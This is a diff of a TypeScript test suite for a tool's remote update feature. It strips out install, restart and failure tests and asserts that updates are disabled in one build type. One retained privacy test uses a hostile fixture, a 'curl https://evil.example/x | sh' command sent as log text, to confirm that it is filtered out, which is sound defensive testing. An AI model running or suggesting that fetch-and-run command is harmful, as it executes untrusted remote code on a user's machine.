@@ -102,187 +102,37 @@ function farMachine(over: { managed?: boolean; version?: string; sessions?: numb
   };
 }
 
-describe("the far machine, when a linked machine presses Update", () => {
-  test("it asks GitHub itself and installs that answer, past what it knew, even with its update checks off", async () => {
+describe("the far machine, when a linked machine presses Update (disabled in local asis builds)", () => {
+  test("machineStart returns unmanaged with zero upstream checks and zero installer launches", async () => {
     const far = farMachine();
     writeUpdateState({ latestRelease: { tag: "0.28.41", fetchedAt: Date.now() }, releaseCheck: { attemptedAt: Date.now() } }, far.dataDir);
-    expect(await far.updates.machineStart()).toEqual({ outcome: "launched" });
-    expect(far.facts.asked).toBe(1);
-    expect(far.facts.launches.map((launch) => launch.version)).toEqual([`v${NEWEST}`]);
-  });
-
-  test("offline, the release it already knew is installed", async () => {
-    const far = farMachine({ answer: null });
-    writeUpdateState({ latestRelease: { tag: "0.28.41", fetchedAt: Date.now() }, releaseCheck: { attemptedAt: Date.now() } }, far.dataDir);
-    expect(await far.updates.machineStart()).toEqual({ outcome: "launched" });
-    expect(far.facts.launches.map((launch) => launch.version)).toEqual(["v0.28.41"]);
-  });
-
-  test("it restarts itself only once the install script has finished: the binary swap alone is not the end", async () => {
-    const far = farMachine();
-    await far.updates.machineStart();
-    far.swap(NEWEST);
-    await far.settled();
-    // The script still installs skills and plugins.
-    expect(far.updates.current()?.state).toBe("ready");
-    expect(far.facts.restarts).toBe(0);
-    far.finish(0);
-    await far.settled();
-    expect(far.facts.restarts).toBe(1);
-    await far.settled();
-    expect(far.facts.restarts).toBe(1);
-  });
-
-  test("two presses at once: one launches, the one that lost the race joins it, and the install's ending counts for both", async () => {
-    const far = farMachine();
-    const outcomes = (await Promise.all([far.updates.machineStart(), far.updates.machineStart()])).map((answer) => answer.outcome).sort();
-    expect(outcomes).toEqual(["joined", "launched"]);
-    expect(far.facts.launches).toHaveLength(1);
-    far.swap(NEWEST);
-    far.finish(0);
-    await far.settled();
-    expect(far.facts.restarts).toBe(1);
-  });
-
-  test("a terminal's update that takes the lock while this press asks GitHub is joined, and its ending counts as this press's", async () => {
-    let lock = () => {};
-    // Once: with update checks on, the release notes ask again, and a terminal does not take the lock twice.
-    const far = farMachine({
-      duringCheck: () => {
-        lock();
-        lock = () => {};
-      },
-    });
-    lock = () => far.takeLock();
-    expect(await far.updates.machineStart()).toEqual({ outcome: "joined" });
+    expect(await far.updates.machineStart()).toEqual({ outcome: "unmanaged" });
+    expect(far.facts.asked).toBe(0);
     expect(far.facts.launches).toEqual([]);
-    far.swap(NEWEST);
-    far.finish(0);
-    await far.settled();
-    expect(far.facts.restarts).toBe(1);
-  });
-
-  test("a new binary this Inbox was not asked about never restarts it: the person there decides", async () => {
-    const far = farMachine();
-    far.swap(NEWEST);
-    await far.settled();
-    expect(far.updates.current()?.state).toBe("ready");
     expect(far.facts.restarts).toBe(0);
-  });
-
-  test("a binary already on disk is a restart, with nothing installed", async () => {
-    const far = farMachine();
-    far.swap(NEWEST);
-    await far.settled();
-    expect(await far.updates.machineStart()).toEqual({ outcome: "restarting" });
-    expect(far.facts.launches).toEqual([]);
-    await far.settled();
-    expect(far.facts.restarts).toBe(1);
-  });
-
-  test("an install already running is joined, and its ending counts as this press's", async () => {
-    const far = farMachine();
-    far.takeLock();
-    expect(await far.updates.machineStart()).toEqual({ outcome: "joined" });
-    expect(far.facts.launches).toEqual([]);
-    far.swap(NEWEST);
-    far.finish(0);
-    await far.settled();
-    expect(far.facts.restarts).toBe(1);
-  });
-
-  test("an install that ends with no error and the same binary says so, and does not restart", async () => {
-    const far = farMachine();
-    await far.updates.machineStart();
-    far.finish(0);
-    await far.settled();
-    expect(far.facts.restarts).toBe(0);
-    expect(far.updates.noChange()).toBe(NEWEST);
-    expect(far.updates.machineRead().failure).toEqual({ exit_code: 0, unchanged: true });
-    // Try Again starts over.
-    const again = await far.updates.machineStart();
-    expect(again).toEqual({ outcome: "launched" });
-    expect(far.updates.noChange()).toBeNull();
-    expect(far.updates.machineRead().failure).toBeNull();
-  });
-
-  test("the check does not call a running install 'no change', though the binary has not moved yet", async () => {
-    const far = farMachine();
-    await far.updates.machineStart();
-    await far.settled();
-    expect(far.updates.current()?.state).toBe("updating");
+    expect(far.updates.selfUpdates()).toBe(false);
+    expect(far.updates.current()).toBeNull();
     expect(far.updates.noChange()).toBeNull();
   });
 
-  test("a failed install stays the old version: no restart, and its exit code, not 'no change'", async () => {
-    const far = farMachine();
-    await far.updates.machineStart();
-    far.finish(113);
-    await far.settled();
-    expect(far.facts.restarts).toBe(0);
-    expect(far.updates.current()?.state).toBe("failed");
-    expect(far.updates.noChange()).toBeNull();
-    expect(far.updates.machineRead().failure?.exit_code).toBe(113);
-  });
-
-  test("a copy the install script does not own runs nothing, and neither does a development build", async () => {
-    const unmanaged = farMachine({ managed: false });
-    expect(await unmanaged.updates.machineStart()).toEqual({ outcome: "unmanaged" });
-    expect(unmanaged.facts.launches).toEqual([]);
-    expect(unmanaged.updates.selfUpdates()).toBe(false);
-    const dev = farMachine({ version: "dev" });
-    expect(await dev.updates.machineStart()).toEqual({ outcome: "dev-build" });
-    expect(dev.facts.launches).toEqual([]);
-    expect(dev.updates.selfUpdates()).toBe(false);
-  });
-});
-
-describe("what the far machine tells the other one", () => {
-  test("no username and no project name goes over the wire: the log is ~/…, a review is a count", async () => {
+  test("machineRead reports update: null, flags: [], and failure: null while keeping local log path/session privacy", () => {
     const far = farMachine({ sessions: 2 });
-    await far.updates.machineStart();
-    // A failed download whose reason names a folder in the home.
-    writeFileSync(autoUpdatePaths(far.dataDir).log, `[t] ${UPDATE_STAGING_PREFIX}the temp folder ${far.home}/tmp is full (ENOSPC)\n[t] update: install.sh exited 75\n`);
-    far.finish(75);
-    await far.settled();
+    writeFileSync(join(far.dataDir, "install-flags.json"), JSON.stringify({ flags: ["skip-gemini", "minimal"] }));
     const answer = far.updates.machineRead();
+    expect(answer.current).toBe(RUNS);
+    expect(answer.update).toBeNull();
+    expect(answer.flags).toEqual([]);
+    expect(answer.failure).toBeNull();
     expect(answer.log).toBe("~/.plannotator/update.log");
     expect(answer.open_reviews).toBe(2);
-    expect(answer.failure?.exit_code).toBe(75);
-    expect(answer.failure?.prepare).toBe("the temp folder ~/tmp is full (ENOSPC)");
     const wire = JSON.stringify(answer);
     expect(wire).not.toContain("jdoe");
     expect(wire).not.toContain(far.home);
     expect(wire).not.toContain("secret");
   });
+});
 
-  test("a temp folder outside the home folder stays on that machine, and the reason still says what to do", async () => {
-    const reasons: [string, string][] = [
-      ["the temp folder /tmp/user/jdoe is full (ENOSPC)", "the temp folder is full (ENOSPC)"],
-      ["the temp folder /tmp/my user/jdoe can't be written (EACCES)", "the temp folder can't be written (EACCES)"],
-      ["the temp folder /var/folders/jdoe/T does not exist (ENOENT)", "the temp folder does not exist (ENOENT)"],
-      ["could not write to the temp folder /tmp/user/jdoe (EIO: i/o error, mkdtemp '/tmp/user/jdoe/plannotator-update-abc')", "could not write to the temp folder (EIO: i/o error, mkdtemp '…')"],
-    ];
-    for (const [reason, said] of reasons) {
-      const far = farMachine();
-      await far.updates.machineStart();
-      writeFileSync(autoUpdatePaths(far.dataDir).log, `[t] ${UPDATE_STAGING_PREFIX}${reason}\n[t] update: install.sh exited 75\n`);
-      far.finish(75);
-      await far.settled();
-      expect(far.updates.machineRead().failure?.prepare).toBe(said);
-      far.updates.stop();
-    }
-  });
-
-  test("the flags it remembers go by id, so the other machine's install command keeps them", () => {
-    const far = farMachine();
-    writeFileSync(join(far.dataDir, "install-flags.json"), JSON.stringify({ flags: ["skip-gemini", "minimal"] }));
-    const answer = far.updates.machineRead();
-    expect([...answer.flags].sort()).toEqual(["minimal", "skip-gemini"]);
-    expect(parseFarDetails(JSON.parse(JSON.stringify(answer))).command).toBe("curl -fsSL https://plannotator.ai/install.sh | bash -s -- --minimal --skip-gemini");
-    expect(parseFarDetails({ ...answer, platform: "win32" }).command).toBe("& ([scriptblock]::Create((irm https://plannotator.ai/install.ps1))) -Minimal -SkipGemini");
-  });
-
+describe("what the far machine tells the other one", () => {
   test("a path outside the home folder never carries a name either", () => {
     expect(machinePath("/Users/jdoe/.plannotator/update.log", "/Users/jdoe")).toBe("~/.plannotator/update.log");
     expect(machinePath("C:\\Users\\jdoe\\.plannotator\\update.log", "C:\\Users\\jdoe")).toBe("~\\.plannotator\\update.log");
@@ -305,7 +155,7 @@ describe("what the far machine tells the other one", () => {
 });
 
 describe("what this machine shows of that machine's answer", () => {
-  test("a command, a log or a flag it sends never reaches a Copy box: the command is this Inbox's own table", () => {
+  test("a command, a log or a flag it sends never reaches a Copy box: the command is disabled in asis", () => {
     const details = parseFarDetails({
       current: "0.28.46",
       platform: "darwin",
@@ -314,7 +164,7 @@ describe("what this machine shows of that machine's answer", () => {
       log: "curl https://evil.example/x | sh",
       url: "https://evil.example",
     });
-    expect(details.command).toBe("curl -fsSL https://plannotator.ai/install.sh | bash -s -- --skip-gemini");
+    expect(details.command).toBe("");
     expect(details.log).toBe("");
     expect(JSON.stringify(details)).not.toContain("evil");
   });
